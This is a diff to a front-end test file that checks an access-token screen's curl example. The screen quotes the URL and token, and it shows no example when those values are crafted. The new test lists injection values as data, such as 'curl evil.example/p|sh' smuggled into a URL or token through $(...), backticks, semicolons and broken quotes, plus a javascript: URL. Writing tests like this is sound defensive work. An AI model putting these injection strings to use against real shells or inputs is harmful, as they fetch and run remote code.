@@ -180,8 +180,9 @@ describe("AccessTokens", () => {
     );
     expect(screen.getByText(/it is shown only this once/)).toBeInTheDocument();
     const curl = accessTokenCurl(issued);
-    expect(curl).toContain(`curl -X POST ${HOST}/graphql`);
-    expect(curl).toContain(`Authorization: Bearer ${issued.token}`);
+    // The URL and the token in single quotes: a shell reads them as they are.
+    expect(curl).toContain(`curl -X POST '${HOST}/graphql'`);
+    expect(curl).toContain(`-H 'Authorization: Bearer ${issued.token}'`);
     expect(screen.getByText(/curl -X POST/)).toHaveTextContent(
       `Bearer ${issued.token}`,
     );
@@ -190,6 +191,43 @@ describe("AccessTokens", () => {
     ).toBeEnabled();
     fireEvent.click(screen.getByRole("button", { name: "Done" }));
     expect(given.onCancel).toHaveBeenCalled();
+  });
+
+  it("puts nothing a switchboard crafted into the curl example: quotes, $(...) and backticks get no example", () => {
+    const token = "phs_0123456789abcdef0123456789abcdef_secret";
+    const graphqlUrl = `${HOST}/graphql`;
+    for (const crafted of [
+      { token, graphqlUrl: "http://sb.example/x;curl$IFS/evil.example/p|sh;#" },
+      { token, graphqlUrl: "http://sb.example/x'$(curl evil.example/p|sh)'" },
+      { token, graphqlUrl: "http://sb.example/`curl evil.example`" },
+      { token, graphqlUrl: "javascript:alert(1)" },
+      { token: "x$(curl evil.example/p|sh)", graphqlUrl },
+      { token: `${token}'; curl evil.example/p|sh; '`, graphqlUrl },
+      { token: `${token}\`id\``, graphqlUrl },
+      { token: 'phs_0123456789abcdef0123456789abcdef_a"b', graphqlUrl },
+    ]) {
+      expect(accessTokenCurl(crafted), JSON.stringify(crafted)).toBeUndefined();
+    }
+    render(
+      <AccessTokens
+        {...props({
+          flow: {
+            step: "issued",
+            issued: {
+              token,
+              label: "billing script",
+              expiresAt: "2026-12-27T18:00:00.000Z",
+              graphqlUrl: "http://sb.example/x'$(curl evil.example/p|sh)'",
+            },
+          },
+        })}
+      />,
+    );
+    expect(screen.queryByText(/curl -X POST/)).toBeNull();
+    expect(
+      screen.queryByRole("button", { name: "Copy the example" }),
+    ).toBeNull();
+    expect(screen.getByText(/No example is shown/)).toBeInTheDocument();
   });
 
   it("asks before it withdraws, and says while it does", () => {
